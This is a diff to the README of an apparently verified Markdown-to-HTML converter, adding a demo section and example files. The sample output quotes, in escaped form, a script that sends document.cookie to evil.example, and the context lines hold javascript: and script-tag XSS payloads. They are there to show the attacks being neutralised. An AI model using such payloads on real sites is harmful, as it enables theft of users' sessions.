@@ -10,6 +10,20 @@ $ printf '# Hi\n\n[click](javascript:alert(1)) <script>alert(1)</script> *ok*\n'
 <p><a href="">click</a> &lt;script&gt;alert(1)&lt;/script&gt; <em>ok</em></p>
 ```
 
+## See it work
+
+![A Markdown post with three attacks in it, beside the HTML that the verified build wrote: the javascript:
+link became href="", and the script and img tags became plain text](examples/attack.png)
+
+Its first three lines, exactly as the verified build wrote them, as GitHub shows them:
+
+<h1>Free prize, click below</h1>
+<p><a href="">Claim it</a>
+&lt;script&gt;fetch(&quot;https://evil.example/?c=&quot; + document.cookie)&lt;/script&gt;</p>
+
+A 24-second demo film is in [`demo/rattle-markdown-demo.mp4`](demo/rattle-markdown-demo.mp4). More examples, each
+with its input, its real output and a picture of both, are in [`examples/`](examples/).
+
 ## The safety promise
 
 Every byte that the converter writes comes from this list, and from nothing else:
@@ -128,6 +142,8 @@ python3 tests/pathological.py out/markdown 300000
 | `markdown/specs/` | The safety promise (`Lib.antt`), lemmas about it (`Facts.antt`, `Tags.antt`), examples (`Examples.antt`) and the claim about system calls (`Filter.antt`) |
 | `markdown/proofs/` | The proofs and the loops' invariants |
 | `tests/` | CommonMark's examples, the attack inputs, the safety checker and the speed tests |
+| `examples/` | Sample inputs, the HTML the verified build wrote for them, and pictures of both |
+| `demo/` | The demo film and the scripts that draw it and the example pictures |
 | `scripts/` | The build steps, without Bazel |
 | `results/RESULTS.md` | The output of the verified build and of each test run |
 
